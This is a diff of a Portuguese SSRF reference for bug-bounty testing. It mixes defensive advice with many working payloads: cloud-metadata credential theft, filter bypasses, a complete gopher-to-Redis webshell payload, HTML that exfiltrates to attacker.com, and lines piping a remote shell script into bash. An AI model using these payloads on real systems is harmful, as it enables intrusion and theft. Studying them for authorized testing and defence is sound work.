@@ -10,9 +10,11 @@ vrt_id: "server_security_misconfiguration.server_side_request_forgery"
 ---
 
 ## Summary
+
 A aplicação busca uma URL controlada pelo usuário, permitindo que o atacante acesse serviços internos, metadata de cloud, arquivos locais e redes restritas a partir do servidor. É uma das falhas de maior impacto em ambientes cloud.
 
 ## Description
+
 SSRF ocorre quando o servidor faz requisições HTTP/DNS com base em entrada do usuário sem validar destino, esquema e resolução. O atacante usa o servidor como proxy para alcançar:
 
 - `localhost` e serviços administrativos internos (Redis, Elasticsearch, Docker, Actuator).
@@ -24,6 +26,7 @@ SSRF ocorre quando o servidor faz requisições HTTP/DNS com base em entrada do 
 Mesmo SSRF "cego" (sem resposta refletida) pode ser confirmado com DNS/HTTP out-of-band, temporização ou mudanças de estado. Em cloud, a combinação com IMDSv1 pode levar ao roubo de credenciais IAM e comprometimento total da conta.
 
 ## Impact
+
 - Roubo de credenciais cloud (AWS/GCP/Azure) e acesso a buckets, bancos e serviços.
 - Acesso e modificação de dados internos, bypass de firewalls e segmentação.
 - RCE via serviços internos (Redis, Docker, Jenkins, Actuator, Consul).
@@ -32,6 +35,7 @@ Mesmo SSRF "cego" (sem resposta refletida) pode ser confirmado com DNS/HTTP out-
 - Impacto CRITICAL; SSRF cego também pode ser crítico quando atinge metadata.
 
 ## Payloads and Bypasses
+
 ```text
 # Localhost e loopback
 http://127.0.0.1
@@ -71,6 +75,7 @@ ldap://127.0.0.1/
 ```
 
 Bypasses de filtros e WAF:
+
 ```text
 # Userinfo / authority confusion
 http://evil.com@127.0.0.1
@@ -100,6 +105,7 @@ https://storage.googleapis.com/...  # redirect para metadata
 ```
 
 Protocolos e esquemas adicionais:
+
 ```text
 # jar: protocol (Java)
 jar:http://127.0.0.1!/
@@ -115,6 +121,7 @@ http://⑯⑨.②⑤④.⑯⑨.②⑤④
 ```
 
 Cloud metadata adicional:
+
 ```text
 # AWS IMDSv2 (requer token PUT com TTL e header X-aws-ec2-metadata-token)
 TOKEN=$(curl -X PUT "http://169.254.169.254/latest/api/token" -H "X-aws-ec2-metadata-token-ttl-seconds: 21600")
@@ -142,6 +149,7 @@ https://metadata.packet.net/metadata
 ```
 
 File read -- Windows:
+
 ```text
 file:///C:/inetpub/wwwroot/web.config
 file:///C:/Windows/System32/config/SAM
@@ -151,6 +159,7 @@ file:///C:/Boot/BCD
 ```
 
 File read -- Linux (adicional):
+
 ```text
 file:///proc/net/tcp
 file:///proc/net/arp
@@ -162,6 +171,7 @@ file:///home/user/.bash_history
 ```
 
 Bypass avancados (payload files):
+
 ```text
 # Variantes de porta e loopback
 http://127.0.0.1:443
@@ -192,6 +202,7 @@ localhost:00011211aaaa
 ```
 
 DigitalOcean metadata:
+
 ```text
 http://169.254.169.254/metadata/v1/
 http://169.254.169.254/metadata/v1/hostname
@@ -200,6 +211,7 @@ http://169.254.169.254/metadata/v1/interfaces/private/0/ipv4/address
 ```
 
 NAT64 bypass (bypassa filtros que so bloqueiam IPv4):
+
 ```text
 # NAT64 local-use prefix -- mapeia IPv4 interno para IPv6
 http://[64:ff9b:1::169.254.169.254]/
@@ -208,6 +220,7 @@ http://[64:ff9b::169.254.169.254]/
 ```
 
 Webhook/callback SSRF:
+
 ```text
 # Funcionalidades que aceitam URL de callback
 webhook_url=http://169.254.169.254/latest/meta-data/
@@ -218,6 +231,7 @@ import_url=http://169.254.169.254/computeMetadata/v1/
 ```
 
 DNS rebinding detalhado:
+
 ```text
 # Setup: dominio com TTL baixo que alterna resolucao
 # 1a resolucao: IP publico (passa validacao de allowlist/blocklist)
@@ -231,6 +245,7 @@ http://7f000001.a9fea9fe.rbndr.us/
 ```
 
 PoC de exfiltracao de credenciais AWS:
+
 ```bash
 curl "https://alvo.com/fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/role-name"
 ```
@@ -240,17 +255,22 @@ Casos reais e mentalidade de ataque (RWBH): Uber (fetch de imagens/avatares), Fa
 ## Advanced Attack Vectors
 
 ### SVG Image Processing SSRF
+
 Aplicacoes que processam SVG server-side (resize, thumbnail, conversao) podem ser exploradas injetando referencias externas no XML:
+
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
 <svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">
   <image xlink:href="http://169.254.169.254/latest/meta-data/iam/security-credentials/" width="100" height="100"/>
 </svg>
 ```
+
 Funciona em bibliotecas como ImageMagick, librsvg, Batik e wkhtmltoimage.
 
 ### GraphQL SSRF
+
 Mutations ou queries GraphQL que aceitam URLs em campos como `sourceUrl`, `webhookUrl`, `avatarUrl`, `importUrl`:
+
 ```graphql
 mutation {
   createWebhook(input: { url: "http://169.254.169.254/latest/meta-data/" }) { id }
@@ -261,16 +281,21 @@ mutation {
 ```
 
 ### WebSocket Proxying
+
 Endpoints que proxeiam conexoes WebSocket podem ser abusados para alcancar servicos internos:
+
 ```text
 GET /ws-proxy?target=ws://127.0.0.1:6379 HTTP/1.1
 Upgrade: websocket
 Connection: Upgrade
 ```
+
 Protocolo WebSocket frequentemente ignora validacoes aplicadas a HTTP.
 
 ### FFmpeg / HLS Video Processing
+
 Aplicacoes que processam video/audio com FFmpeg podem ser exploradas via playlist M3U8:
+
 ```text
 #EXTM3U
 #EXT-X-MEDIA-SEQUENCE:0
@@ -278,10 +303,13 @@ Aplicacoes que processam video/audio com FFmpeg podem ser exploradas via playlis
 concat:http://169.254.169.254/latest/meta-data/iam/security-credentials/
 #EXT-X-ENDLIST
 ```
+
 Upload de arquivo `.m3u8` ou `.avi` com payload HLS embutido.
 
 ### Headless PDF Renderer XSS-to-SSRF
+
 Aplicacoes que geram PDF a partir de HTML (wkhtmltopdf, Puppeteer, Chrome headless) podem ser exploradas com JavaScript no HTML de entrada:
+
 ```html
 <iframe src="file:///etc/passwd" width="800" height="600"></iframe>
 
@@ -294,14 +322,18 @@ new Image().src = "http://attacker.com/exfil?" + btoa(xhr.responseText);
 ```
 
 ### CRLF-to-SSRF
+
 Injecao de CRLF em parametros de URL pode alterar o Host header da requisicao server-side:
+
 ```text
 url=http://allowed.com%0d%0aHost:%20169.254.169.254
 url=http://allowed.com%0d%0a%0d%0aGET%20/latest/meta-data/%20HTTP/1.1%0d%0aHost:%20169.254.169.254
 ```
 
 ### SSRF via Header Injection
+
 Headers HTTP controlados pelo usuario que sao repropagados pelo servidor em requisicoes internas:
+
 ```text
 Referer: http://169.254.169.254/latest/meta-data/
 X-Forwarded-For: 127.0.0.1
@@ -311,7 +343,9 @@ Client-IP: 127.0.0.1
 ```
 
 ### Command Injection via SSRF
+
 Quando o fetch e implementado via `curl`, `wget` ou subprocess:
+
 ```text
 url=http://YOUR_OOB?$(whoami)
 url=http://YOUR_OOB?`id`
@@ -319,6 +353,7 @@ url=|curl http://attacker.com/shell.sh|bash
 ```
 
 ## Target Context (Crawler Hints)
+
 - **Parâmetros comuns:** `url`, `uri`, `link`, `src`, `source`, `dest`, `destination`, `redirect`, `proxy`, `fetch`, `image`, `imageUrl`, `avatar`, `avatarUrl`, `callback`, `webhook`, `feed`, `host`, `port`, `path`, `file`, `load`, `import`, `site`, `html`, `u`, `rurl`, `preview`, `screenshot`, `pdf`, `export`.
 - **Paths comuns:** `/api/fetch`, `/api/proxy`, `/api/image`, `/upload`, `/avatar`, `/webhook`, `/import`, `/preview`, `/screenshot`, `/render`, `/pdf`, `/integrations`, `/graphql`.
 - **Sinais:** URL completa aceita; parâmetro `url` refletido em requisição server-side; funcionalidades de importação, preview, avatar, webhook, geração de PDF/screenshot; SSRF cego via DNS/HTTP OOB.
@@ -341,6 +376,7 @@ url=|curl http://attacker.com/shell.sh|bash
 **Fontes**: CVE List v5 (cvelistV5), NVD, advisories dos vendors.
 
 ## Escalation Techniques
+
 - **Roubo de credenciais cloud:** SSRF para `169.254.169.254/latest/meta-data/iam/security-credentials/ROLE_NAME` (AWS) exfiltra access key, secret key e session token. Em GCP, usar `metadata.google.internal/computeMetadata/v1beta1/instance/service-accounts/default/token` (v1beta1 nao exige header `Metadata-Flavor`). Ref: Shopify H1 #341876 (ROOT em todas as instancias via SSRF->metadata, 585 upvotes) e HackerOne H1 #2262382 ($25,000 bounty via metadata exfiltration).
 - **Port scanning e mapeamento de rede:** variar host (`10.0.0.1-255`) e porta (`22, 80, 443, 3306, 5432, 6379, 8080, 8443`) e observar diferencas em status code (200 vs 500) e tempo de resposta para inferir topologia interna e servicos ativos.
 - **Bypass de controle de acesso:** usar o servidor como proxy para acessar paineis administrativos internos (`admin.example.com`, `internal-api.local`) que confiam no IP de origem.
@@ -352,16 +388,23 @@ url=|curl http://attacker.com/shell.sh|bash
 - **DNS rebinding para bypass de validacao:** dominio com TTL baixo que alterna entre IP publico (passa validacao) e IP interno (169.254.169.254) no momento do fetch. Ref: PortSwigger MCP H1 #3176157 (144 upvotes). Ferramentas: rbndr.us, rebinder, singularity.
 - **NAT64 bypass:** usar prefixo `64:ff9b:1::/48` para mapear enderecos IPv4 internos para IPv6, bypassing filtros que so bloqueiam IPv4. Ref: arkadiyt-projects H1 #3634400 (65 upvotes).
 - **Gopher-to-Redis webshell:** payload completo via protocolo gopher para plantar webshell no servidor via Redis:
+
 ```text
 gopher://127.0.0.1:6379/_*1%0d%0a$8%0d%0aFLUSHALL%0d%0a*3%0d%0a$3%0d%0aSET%0d%0a$1%0d%0a1%0d%0a$34%0d%0a%0a%0a<?php system($_GET['cmd']); ?>%0a%0a%0d%0a*4%0d%0a$6%0d%0aCONFIG%0d%0a$3%0d%0aSET%0d%0a$3%0d%0adir%0d%0a$13%0d%0a/var/www/html%0d%0a*4%0d%0a$6%0d%0aCONFIG%0d%0a$3%0d%0aSET%0d%0a$10%0d%0adbfilename%0d%0a$9%0d%0ashell.php%0d%0a*1%0d%0a$4%0d%0aSAVE%0d%0a
 ```
-Equivalente a: FLUSHALL -> SET 1 "<?php system($_GET['cmd']); ?>" -> CONFIG SET dir /var/www/html -> CONFIG SET dbfilename shell.php -> SAVE.
+
+Equivalente a: `FLUSHALL -> SET 1 "<?php system($_GET['cmd']); ?>" -> CONFIG SET dir /var/www/html -> CONFIG SET dbfilename shell.php -> SAVE`.
+
 - **Gopher-to-MongoDB:** injecao via gopher para criar usuario admin no MongoDB (porta 27017):
+
 ```text
 gopher://127.0.0.1:27017/_<raw-mongodb-wire-protocol-payload>
 ```
+
 Usar ferramentas como Gopherus3 para gerar payloads MongoDB wire protocol.
+
 - **PDF renderer file read:** em aplicacoes que renderizam HTML para PDF (wkhtmltopdf, Puppeteer), injetar iframes para leitura de arquivos e XHR para metadata:
+
 ```html
 <iframe src="file:///etc/passwd"></iframe>
 <iframe src="file:///proc/self/environ"></iframe>
@@ -374,6 +417,7 @@ Usar ferramentas como Gopherus3 para gerar payloads MongoDB wire protocol.
 ```
 
 ## Hunting Methodology
+
 1. Identificar features que buscam recursos externos: webhooks, upload por URL, previews, screenshots, PDF generation, avatares, integracao com servicos externos, proxies.
 2. Testar endpoints com URLs internas: `http://127.0.0.1`, `http://169.254.169.254/latest/meta-data/`, `http://[::1]`.
 3. Para SSRF regular: observar se a resposta contem banners de servico, conteudo de paginas internas ou dados de metadata.
@@ -402,6 +446,7 @@ Usar ferramentas como Gopherus3 para gerar payloads MongoDB wire protocol.
 | #411865 | Mail.Ru | 165 | $5,000 | Full-read SSRF em servico de imagens |
 
 ## False Positive Indicators
+
 - Servidor retorna erro generico para qualquer URL invalida, nao apenas para ranges internos -- pode ser validacao de formato, nao SSRF.
 - Requisicao DNS out-of-band e recebida mas sem HTTP follow-up -- indica que o servidor resolve DNS mas pode ter firewall de egress bloqueando conexoes.
 - Resposta identica para `127.0.0.1` e para dominio publico invalido -- a aplicacao pode estar rejeitando todas as URLs sem busca-las.
@@ -410,10 +455,12 @@ Usar ferramentas como Gopherus3 para gerar payloads MongoDB wire protocol.
 - IMDSv2 ativo (requer token via PUT com hop limit) -- SSRF nao consegue obter o token, metadata retorna 401.
 
 ## Tools
+
 - **Interactsh / Burp Collaborator:** deteccao out-of-band (OOB) -- confirma SSRF cego via callback DNS/HTTP para servidor controlado.
 - **SSRFmap:** fuzzer e framework de exploracao automatizada de SSRF; suporta multiplos protocolos e chains de escalacao.
 - **Gopherus3:** gerador de payloads gopher para Redis, MySQL, PostgreSQL, FastCGI, SMTP, MongoDB e outros servicos internos.
 - **Pipeline de recon:**
+
 ```bash
 subfinder -d alvo.com -silent | httpx -silent > live.txt
 cat live.txt | gau --threads 5 | gf ssrf > ssrf_candidates.txt
@@ -421,6 +468,7 @@ nuclei -l ssrf_candidates.txt -t ssrf/ -o ssrf_results.txt
 ```
 
 ## Recommendation
+
 1. Preferir allowlist de hosts, portas e esquemas necessários; nunca aceitar URL arbitrária.
 2. Resolver o DNS no servidor, validar todos os IPs retornados e bloquear faixas privadas, loopback, link-local, multicast e metadata. Repetir a validação após cada redirect.
 3. Desabilitar redirects automáticos ou limitar a mesma origem/allowlist; validar cada salto.
@@ -430,6 +478,7 @@ nuclei -l ssrf_candidates.txt -t ssrf/ -o ssrf_results.txt
 7. Segmentar a rede: o serviço que faz fetch não deve alcançar o plano de controle, bancos ou metadata.
 8. Usar proxy egress com allowlist, autenticação e logging; inspecionar respostas e limitar tamanho/tempo.
 9. Exemplo Java:
+
 ```java
 private static final Set<String> ALLOWED_HOSTS = Set.of("images.alvo.com", "cdn.alvo.com");
 
@@ -445,9 +494,11 @@ for (InetAddress a : addrs) {
 }
 HttpClient.newBuilder().followRedirects(HttpClient.Redirect.NEVER).build();
 ```
-10. Monitorar requisicoes para metadata e ranges privados; alertar sobre tentativas.
+
+1. Monitorar requisicoes para metadata e ranges privados; alertar sobre tentativas.
 
 ## Sources
+
 - "The Ultimate Guide to SSRF" -- Lostsec, InfoSec Write-ups, Oct 2026
 - Payload files: `ssrf.txt`, `ssrfBypass-payloads.txt` (colecao local)
 - Bug Bounty Bootcamp (Vickie Li) -- base conceitual
